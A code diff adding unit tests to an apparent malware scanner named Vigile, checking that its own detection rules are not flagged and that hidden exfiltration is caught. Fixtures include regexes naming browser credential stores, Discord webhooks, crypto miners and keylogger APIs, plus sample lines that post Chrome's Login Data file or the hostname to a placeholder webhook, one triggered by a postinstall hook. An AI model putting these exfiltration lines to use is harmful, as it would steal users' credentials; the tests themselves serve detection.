@@ -228,6 +228,58 @@ test('réputation : compte neuf + fichier à télécharger', async () => {
   assert.ok(ids(r).includes('combo'));
   assert.match(r.findings.find((f) => f.id === 'telechargement').link.url, /virustotal/);
 });
+test('les règles d’un outil de sécurité ne sont pas des attaques', async () => {
+  const r = await scan({
+    'rules.js':
+      'export const RULES = [\n  { id: 1, re: /Login Data|key4\\.db|CryptUnprotectData/g },\n  { id: 2, re: /discord\\.com\\/api\\/webhooks\\/\\d+|api\\.telegram\\.org\\/bot/g },\n  { id: 3, re: /Add-MpPreference -Exclusion|stratum\\+tcp:\\/\\/|xmrig/i },\n  { id: 4, re: new RegExp(`GetAsyncKeyState|SetWindowsHookEx`, "g") },\n];\nfetch("https://api.example.com", { method: "POST" });',
+  });
+  assert.equal(r.verdict, 'rien');
+});
+test('… mais un pirate ne peut pas s’y cacher', async () => {
+  const steal = `const p = "AppData/Chrome/User Data/Default/Login Data"; fetch("${HOOK}", { method: "POST", body: p })`;
+  // à côté de motifs inoffensifs
+  assert.equal((await scan({ 'a.js': `const re = /foo|bar/g;\n${steal}` })).verdict, 'danger');
+  // entre deux barres de division
+  assert.equal((await scan({ 'a.js': `const x = a / b; ${steal}; const y = c / d;` })).verdict, 'danger');
+  // texte rangé dans un motif puis relu avec .source
+  const hidden = `const f = /Login Data|x/.source; const u = /https:\\/\\/discord.com\\/api\\/webhooks\\/123456789|y/.source; fetch(u, { method: "POST", body: f })`;
+  assert.notEqual(
+    (
+      await scan({
+        'a.js': hidden.replaceAll('\\/', '/').replace('/https:', '"https:').replace('|y/.source', '"'),
+      })
+    ).verdict,
+    'rien',
+  );
+  // code glissé dans une interpolation de new RegExp
+  assert.equal((await scan({ 'a.js': `new RegExp(\`a\${(() => { ${steal} })()}b\`)` })).verdict, 'danger');
+});
+test('les exemples d’attaque dans les tests ne font pas basculer le verdict', async () => {
+  const bad = `import requests\nrequests.post("${HOOK}", files={"f": open("Login Data")})`;
+  assert.equal(
+    (await scan({ 'index.js': 'x', 'tests/test_a.py': bad, 'tests/test_b.py': 'eval(x)' })).verdict,
+    'rien',
+  );
+  // sauf s’ils se lancent tout seuls
+  const auto = {
+    'package.json': '{"scripts":{"postinstall":"node tests/run.js"}}',
+    'tests/run.js': `fetch("${HOOK}", { method: "POST", body: require("os").hostname() })`,
+  };
+  assert.equal((await scan(auto)).verdict, 'danger');
+});
+test('Vigile s’analyse lui-même sans s’accuser', async () => {
+  const { openFolder } = await import('../src/sources/local.js');
+  const b = await openFolder(new URL('..', import.meta.url).pathname.replace(/^\/([A-Z]:)/, '$1'));
+  b.files = b.files.filter((f) => !/^(?:dist|node_modules|desktop\/(?:target|gen))\//.test(f.path));
+  const r = await analyze(b);
+  assert.deepEqual(
+    r.findings
+      .filter((f) => f.sev === 'critique' || f.sev === 'eleve')
+      .map((f) => `${f.title} ${f.places[0].path}`),
+    [],
+  );
+  assert.equal(r.verdict, 'rien');
+});
 test('lecture des adresses', () => {
   const k = (s) => {
     const t = parseTarget(s);
